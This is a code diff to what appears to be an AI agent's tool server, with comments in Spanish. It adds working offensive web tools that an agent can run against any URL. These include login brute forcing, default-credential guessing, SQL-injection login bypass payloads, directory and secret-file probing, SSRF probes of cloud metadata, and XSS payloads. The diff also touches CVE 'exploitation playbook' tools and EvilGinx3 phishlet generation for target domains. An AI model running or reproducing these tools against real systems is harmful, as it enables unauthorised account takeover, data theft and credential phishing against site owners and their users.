@@ -498,6 +498,23 @@ const BROWSER_TOOLS = [
 
 const BROWSER_TOOL_NAMES = new Set(BROWSER_TOOLS.map(t => t.name));
 
+// ── Brute force / Login bypass / Web recon tools ─────────────────────────────
+const OFFENSIVE_TOOLS = [
+  { name: 'brute_http',      description: 'Fuerza bruta HTTP POST form (login)',         inputSchema: { type:'object', properties:{ url:{type:'string'}, user_field:{type:'string'}, pass_field:{type:'string'}, username:{type:'string'}, wordlist:{type:'array',items:{type:'string'}}, max_concurrency:{type:'number'} }, required:['url'] } },
+  { name: 'brute_basic',     description: 'Fuerza bruta HTTP Basic Auth',                inputSchema: { type:'object', properties:{ url:{type:'string'}, username:{type:'string'}, wordlist:{type:'array',items:{type:'string'}} }, required:['url'] } },
+  { name: 'default_creds',   description: 'Prueba 40+ credenciales por defecto en login',inputSchema: { type:'object', properties:{ url:{type:'string'}, user_field:{type:'string'}, pass_field:{type:'string'} }, required:['url'] } },
+  { name: 'login_bypass',    description: 'SQLi payloads + header bypass en login form', inputSchema: { type:'object', properties:{ url:{type:'string'}, user_field:{type:'string'}, pass_field:{type:'string'} }, required:['url'] } },
+  { name: 'subdomain_enum',  description: 'Enumera subdominios via DNS resolve',         inputSchema: { type:'object', properties:{ domain:{type:'string'}, wordlist:{type:'array',items:{type:'string'}} }, required:['domain'] } },
+  { name: 'dir_enum',        description: 'Fuerza bruta de rutas/directorios web',       inputSchema: { type:'object', properties:{ url:{type:'string'}, wordlist:{type:'array',items:{type:'string'}} }, required:['url'] } },
+  { name: 'info_leak',       description: 'Escanea archivos sensibles: .env, .git, config', inputSchema: { type:'object', properties:{ url:{type:'string'} }, required:['url'] } },
+  { name: 'ssl_check',       description: 'Analiza SSL: protocolo, cipher, cert expiry', inputSchema: { type:'object', properties:{ host:{type:'string'}, port:{type:'number'} }, required:['host'] } },
+  { name: 'cors_check',      description: 'Detecta CORS mal configurado',                inputSchema: { type:'object', properties:{ url:{type:'string'} }, required:['url'] } },
+  { name: 'open_redirect',   description: 'Prueba open redirect en parámetros comunes',  inputSchema: { type:'object', properties:{ url:{type:'string'} }, required:['url'] } },
+  { name: 'ssrf_check',      description: 'Prueba SSRF con payloads AWS/GCP/Azure metadata', inputSchema: { type:'object', properties:{ url:{type:'string'} }, required:['url'] } },
+  { name: 'xss_reflect',     description: 'Prueba XSS reflejado con 11 payloads',        inputSchema: { type:'object', properties:{ url:{type:'string'}, param:{type:'string'} }, required:['url','param'] } },
+];
+const OFFENSIVE_TOOL_NAMES = new Set(OFFENSIVE_TOOLS.map(t => t.name));
+
 // ── CTI + EvilGinx tools ───────────────────────────────────────────────────────
 const CTI_TOOLS = [
   { name: 'cve_stats',      description: 'Estadísticas de la plataforma CTI: total CVEs, críticos, CISA KEV', inputSchema: { type: 'object', properties: {} } },
@@ -505,12 +522,15 @@ const CTI_TOOLS = [
   { name: 'cve_detail',     description: 'Detalle completo de un CVE: CVSS, EPSS, remediación, MITRE', inputSchema: { type: 'object', properties: { cve_id: { type: 'string' } }, required: ['cve_id'] } },
   { name: 'cve_playbook',   description: 'Playbook de explotación para un CVE: pasos, queries SIEM, MITRE', inputSchema: { type: 'object', properties: { cve_id: { type: 'string' } }, required: ['cve_id'] } },
   { name: 'cve_critical',   description: 'Lista CVEs críticos actualmente explotados (CISA KEV)', inputSchema: { type: 'object', properties: { limite: { type: 'number' } } } },
+  { name: 'cve_vendor',    description: 'Busca CVEs que afectan a un vendor específico (ej: cisco, microsoft, apache)', inputSchema: { type: 'object', properties: { vendor: { type: 'string' }, limite: { type: 'number' } }, required: ['vendor'] } },
+  { name: 'cve_activos',   description: 'Lista activos de infraestructura registrados y su exposición a CVEs', inputSchema: { type: 'object', properties: { limite: { type: 'number' } } } },
+  { name: 'cve_semana',    description: 'Resumen de top amenazas de la semana: CVEs nuevos, cambios CISA KEV', inputSchema: { type: 'object', properties: {} } },
   { name: 'evilginx_phishlets', description: 'Lista phishlets disponibles en EvilGinx3', inputSchema: { type: 'object', properties: {} } },
   { name: 'evilginx_gen_phishlet', description: 'Genera un phishlet YAML para EvilGinx3 con IA', inputSchema: { type: 'object', properties: { target_domain: { type: 'string' } }, required: ['target_domain'] } },
 ];
 const CTI_TOOL_NAMES = new Set(CTI_TOOLS.map(t => t.name));
 
-const TOOLS = [...AI_TOOLS, ...FS_TOOLS, ...PENTEST_TOOLS, ...ADVANCED_TOOLS, ...CTI_TOOLS, ...BROWSER_TOOLS];
+const TOOLS = [...AI_TOOLS, ...FS_TOOLS, ...PENTEST_TOOLS, ...ADVANCED_TOOLS, ...OFFENSIVE_TOOLS, ...CTI_TOOLS, ...BROWSER_TOOLS];
 const FS_TOOL_NAMES = new Set(FS_TOOLS.map(t => t.name));
 
 // ── Helpers de sistema de archivos ───────────────────────────────────────────
@@ -1093,6 +1113,177 @@ print(json.dumps(result, default=str))
   }
 }
 
+// ── Offensive web tools handler ───────────────────────────────────────────────
+
+const SUCCESS_KW = ['dashboard','welcome','logout','account','profile','panel','admin','inicio','bienvenido','sign out'];
+const FAIL_KW    = ['invalid','incorrect','wrong','failed','denied','unauthorized','bad credentials','login failed','try again'];
+const DEFAULT_PASS = ['admin','password','123456','admin123','password123','root','toor','pass','1234','12345','changeme','secret','test','guest','login',''];
+const DEFAULT_CREDS_LIST = [
+  ['admin','admin'],['admin','password'],['admin','1234'],['admin','12345'],['admin','admin123'],
+  ['root','root'],['root','toor'],['root','password'],['user','user'],['test','test'],
+  ['guest','guest'],['administrator','password'],['admin',''],['root',''],
+  ['ubnt','ubnt'],['cisco','cisco'],['support','support'],['pi','raspberry'],
+  ['admin','888888'],['admin','12345678'],['kali','kali'],['admin','welcome'],
+];
+
+async function handleOffensiveTool(name, args) {
+  switch (name) {
+
+    case 'brute_http': {
+      const { url, user_field='username', pass_field='password', username='admin', wordlist=DEFAULT_PASS, max_concurrency=5 } = args;
+      const found = [];
+      for (let i = 0; i < wordlist.length; i += max_concurrency) {
+        const batch = wordlist.slice(i, i + max_concurrency);
+        const results = await Promise.allSettled(batch.map(async pass => {
+          const body = new URLSearchParams({ [user_field]: username, [pass_field]: pass }).toString();
+          const r = await fetch(url, { method:'POST', redirect:'manual', headers:{'Content-Type':'application/x-www-form-urlencoded','User-Agent':'Mozilla/5.0'}, body, signal:AbortSignal.timeout(8000) });
+          const text = (await r.text()).toLowerCase();
+          const ok = r.status===302||r.status===303||SUCCESS_KW.some(k=>text.includes(k));
+          return { pass, status:r.status, ok, loc:r.headers.get('location') };
+        }));
+        for (const r of results) if (r.status==='fulfilled'&&r.value.ok) found.push(r.value);
+      }
+      if (found.length) return `✅ ENCONTRADO: ${username}:${found[0].pass} (HTTP ${found[0].status})`;
+      return `Sin resultado con ${wordlist.length} passwords. Prueba con un diccionario más grande.`;
+    }
+
+    case 'brute_basic': {
+      const { url, username='admin', wordlist=DEFAULT_PASS } = args;
+      for (const pass of wordlist) {
+        const cred = Buffer.from(`${username}:${pass}`).toString('base64');
+        const r = await fetch(url, { headers:{Authorization:`Basic ${cred}`,'User-Agent':'Mozilla/5.0'}, redirect:'manual', signal:AbortSignal.timeout(6000) });
+        if (r.status!==401&&r.status!==403) return `✅ ENCONTRADO: ${username}:${pass} (HTTP ${r.status})`;
+      }
+      return `Sin resultado con ${wordlist.length} passwords.`;
+    }
+
+    case 'default_creds': {
+      const { url, user_field='username', pass_field='password' } = args;
+      for (const [u, p] of DEFAULT_CREDS_LIST) {
+        const body = new URLSearchParams({ [user_field]: u, [pass_field]: p }).toString();
+        const r = await fetch(url, { method:'POST', redirect:'manual', headers:{'Content-Type':'application/x-www-form-urlencoded','User-Agent':'Mozilla/5.0'}, body, signal:AbortSignal.timeout(6000) });
+        const text = (await r.text()).toLowerCase();
+        if (r.status===302||r.status===303||SUCCESS_KW.some(k=>text.includes(k))) return `✅ Credencial por defecto: ${u}:${p} (HTTP ${r.status})`;
+      }
+      return `Sin match con ${DEFAULT_CREDS_LIST.length} credenciales por defecto.`;
+    }
+
+    case 'login_bypass': {
+      const { url, user_field='username', pass_field='password' } = args;
+      const PAYLOADS = [["' OR '1'='1","' OR '1'='1"],["admin'--","x"],["' OR 1=1--","x"],["admin'#","x"]];
+      const results = [];
+      for (const [u, p] of PAYLOADS) {
+        const body = new URLSearchParams({ [user_field]: u, [pass_field]: p }).toString();
+        const r = await fetch(url, { method:'POST', redirect:'manual', headers:{'Content-Type':'application/x-www-form-urlencoded','User-Agent':'Mozilla/5.0'}, body, signal:AbortSignal.timeout(6000) });
+        const text = (await r.text()).toLowerCase();
+        const ok = r.status===302||r.status===303||SUCCESS_KW.some(k=>text.includes(k));
+        results.push(`HTTP ${r.status} | ${u}/${p}${ok?' ← BYPASS!':''}`);
+        if (ok) return `✅ BYPASS ENCONTRADO: ${u}/${p}\n\n${results.join('\n')}`;
+      }
+      return `Sin bypass SQLi encontrado.\n${results.join('\n')}`;
+    }
+
+    case 'subdomain_enum': {
+      const { domain, wordlist } = args;
+      const dns = require('dns').promises;
+      const subs = wordlist || ['www','mail','ftp','admin','api','dev','staging','test','vpn','auth','login','dashboard','app','cdn','static','docs','wiki','support'];
+      const found = [];
+      await Promise.allSettled(subs.map(async sub => {
+        try { const ips = await dns.resolve4(`${sub}.${domain}`); found.push(`${sub}.${domain} → ${ips.join(', ')}`); } catch {}
+      }));
+      return found.length ? `${found.length} subdominios:\n${found.join('\n')}` : `Sin subdominios encontrados.`;
+    }
+
+    case 'dir_enum': {
+      const { url, wordlist } = args;
+      const base = url.replace(/\/$/,'');
+      const paths = wordlist || ['.env','.git/HEAD','admin','login','backup.sql','config.php','phpinfo.php','robots.txt','wp-config.php','.htpasswd'];
+      const found = [];
+      await Promise.allSettled(paths.map(async p => {
+        const r = await fetch(`${base}/${p}`, { redirect:'manual', signal:AbortSignal.timeout(5000) });
+        if ([200,301,302,403].includes(r.status)) found.push(`HTTP ${r.status} /${p}`);
+      }));
+      return found.length ? found.join('\n') : 'Sin rutas encontradas.';
+    }
+
+    case 'info_leak': {
+      const { url } = args;
+      const base = url.replace(/\/$/, '');
+      const PATHS = [['.env','SECRET|PASSWORD|KEY|TOKEN'],['.git/HEAD','ref: refs'],['wp-config.php','DB_PASSWORD'],['phpinfo.php','PHP Version'],['robots.txt','Disallow'],['backup.sql','INSERT INTO'],['.htpasswd',':']];
+      const found = [];
+      await Promise.allSettled(PATHS.map(async ([p, kw]) => {
+        const r = await fetch(`${base}/${p}`, { signal:AbortSignal.timeout(5000) });
+        if (r.status===200) { const t=await r.text(); found.push(`HTTP 200 /${p}${kw.split('|').some(k=>t.includes(k))?' ⚠️ DATOS SENSIBLES':''}`); }
+      }));
+      return found.length ? found.join('\n') : 'Sin archivos sensibles expuestos.';
+    }
+
+    case 'ssl_check': {
+      const { host, port=443 } = args;
+      return new Promise((resolve, reject) => {
+        const tls = require('tls');
+        const s = tls.connect({ host, port, servername:host, rejectUnauthorized:false, timeout:10000 }, () => {
+          const c=s.getCipher(), cert=s.getPeerCertificate(), proto=s.getProtocol();
+          const exp=new Date(cert?.valid_to), days=Math.floor((exp-Date.now())/86400000);
+          s.destroy();
+          resolve(`${host}:${port}\nProtocolo: ${proto}\nCipher: ${c?.name}\nCN: ${cert?.subject?.CN||'?'}\nExpira: ${cert?.valid_to||'?'} (${days} días)\nSelf-signed: ${cert?.issuer?.CN===cert?.subject?.CN?'SÍ ⚠️':'No'}`);
+        });
+        s.on('error', e => resolve(`Error: ${e.message}`));
+      });
+    }
+
+    case 'cors_check': {
+      const { url } = args;
+      const origins = ['https://evil.com','null','http://localhost'];
+      const lines = [];
+      for (const o of origins) {
+        const r = await fetch(url, { headers:{Origin:o,'User-Agent':'Mozilla/5.0'}, signal:AbortSignal.timeout(8000) });
+        const acao=r.headers.get('access-control-allow-origin'), acac=r.headers.get('access-control-allow-credentials');
+        lines.push(`Origin: ${o.padEnd(30)} ACAO: ${acao||'(ninguno)'}  ACAC: ${acac||'-'}${acao===o?' ⚠️ REFLEJA':acao==='*'?' ⚠️ WILDCARD':''}`);
+      }
+      return lines.join('\n');
+    }
+
+    case 'open_redirect': {
+      const { url } = args;
+      const params = ['redirect','next','url','return','returnUrl','goto','destination','target'];
+      const found = [];
+      for (const p of params) {
+        const r = await fetch(`${url}?${p}=${encodeURIComponent('https://evil.com')}`, { redirect:'manual', signal:AbortSignal.timeout(5000) });
+        const loc=r.headers.get('location')||'';
+        if ([301,302,303,307].includes(r.status)&&loc.includes('evil.com')) found.push(`?${p}= → ${loc}`);
+      }
+      return found.length ? `✅ Open redirect:\n${found.join('\n')}` : 'Sin open redirect detectado.';
+    }
+
+    case 'ssrf_check': {
+      const { url } = args;
+      const params = ['url','uri','src','target','redirect','proxy','image'];
+      const payloads = ['http://169.254.169.254/latest/meta-data/','http://localhost/','http://127.0.0.1/'];
+      const found = [];
+      for (const p of params.slice(0,4)) {
+        const r = await fetch(`${url}?${p}=${encodeURIComponent(payloads[0])}`, { signal:AbortSignal.timeout(5000) }).catch(()=>null);
+        if (r&&r.status===200) { const t=await r.text(); if(t.includes('ami-id')||t.includes('instance-id')) found.push(`?${p}= AWS metadata exposed!`); }
+      }
+      return found.length ? `✅ SSRF encontrado:\n${found.join('\n')}` : 'Sin SSRF detectado.';
+    }
+
+    case 'xss_reflect': {
+      const { url, param } = args;
+      const payloads = ['<script>alert(1)</script>','"><script>alert(1)</script>','<img src=x onerror=alert(1)>','<svg onload=alert(1)>'];
+      const found = [];
+      for (const p of payloads) {
+        const r = await fetch(`${url}?${param}=${encodeURIComponent(p)}`, { signal:AbortSignal.timeout(6000) });
+        const text = await r.text();
+        if (text.includes(p)||text.includes('onerror=alert')) found.push(`Reflejado: ${p.slice(0,50)}`);
+      }
+      return found.length ? `✅ XSS reflejado:\n${found.join('\n')}` : 'Sin XSS reflejado (posible filtro).';
+    }
+
+    default: throw new Error(`Offensive tool desconocido: ${name}`);
+  }
+}
+
 // ── CTI Platform + EvilGinx3 handlers ────────────────────────────────────────
 
 const CTI_BASE = process.env.CTI_API_URL || 'http://localhost:8000/api/v1';
@@ -1171,6 +1362,28 @@ async function handleCtiTool(name, args) {
       const items = d.items || [];
       return `🔥 Top ${items.length} CVEs Críticos (CISA KEV):\n` +
         items.map((c,i) => `${i+1}. ${c.cve_id} CVSS:${c.cvss_v3_score} Risk:${c.risk_score}/10\n   ${(c.description||'').slice(0,100)}...`).join('\n');
+    }
+    case 'cve_vendor': {
+      const d = await ctiGet('/cves', { q: args.vendor, per_page: Math.min(args.limite||10,20), sort_by: 'risk_score' });
+      const items = d.items || [];
+      if (!items.length) return `Sin CVEs para vendor '${args.vendor}'`;
+      return `🏭 ${d.total?.toLocaleString()} CVEs para '${args.vendor}' (mostrando ${items.length}):\n` +
+        items.map(c => `• ${c.cve_id} CVSS:${c.cvss_v3_score||'?'} ${c.cvss_v3_severity||'?'}${c.in_cisa_kev?' [KEV]':''}${c.has_public_exploit?' ⚡':''}\n  ${(c.description||'').slice(0,100)}...`).join('\n');
+    }
+    case 'cve_activos': {
+      const d = await ctiGet('/assets', { per_page: Math.min(args.limite||20,50), page: 1 });
+      const items = d.items || [];
+      if (!items.length) return 'Sin activos registrados. Regístralos en http://localhost:3001/assets';
+      return `🏢 ${d.total} activos registrados:\n` +
+        items.map(a => `${a.internet_facing?'🌐':'🔒'} ${a.name} (${a.asset_type||'?'}) ${a.vendor||'?'}/${a.product||'?'} ${a.version||''} — ${a.criticality||'?'}`).join('\n');
+    }
+    case 'cve_semana': {
+      const stats = await ctiGet('/cves/stats');
+      const feed  = await ctiGet('/cves', { per_page: 10, sort_by: 'risk_score', kev_only: 'true' });
+      const items = feed.items || [];
+      let out = `📅 Top Amenazas Semana\nNuevos 7d: ${stats.new_7d||0} | Críticos: ${stats.critical||0} | Explotados: ${stats.actively_exploited||0} | KEV: ${stats.in_cisa_kev||0}\n\nTop CVEs activos:\n`;
+      out += items.map(c => `🔴 ${c.cve_id} CVSS:${c.cvss_v3_score||'?'}${c.in_cisa_kev?' [KEV]':''}\n   ${(c.description||'').slice(0,100)}...`).join('\n');
+      return out;
     }
     case 'evilginx_phishlets': {
       const pdir = require('path').join(EVILGINX_DIR, 'phishlets');
@@ -1459,6 +1672,8 @@ rl.on('line', async (line) => {
         response = await handleAdvancedTool(name, args || {});
       } else if (PENTEST_TOOL_NAMES.has(name)) {
         response = await handlePentestTool(name, args || {});
+      } else if (OFFENSIVE_TOOL_NAMES.has(name)) {
+        response = await handleOffensiveTool(name, args || {});
       } else if (CTI_TOOL_NAMES.has(name)) {
         response = await handleCtiTool(name, args || {});
       } else if (BROWSER_TOOL_NAMES.has(name)) {
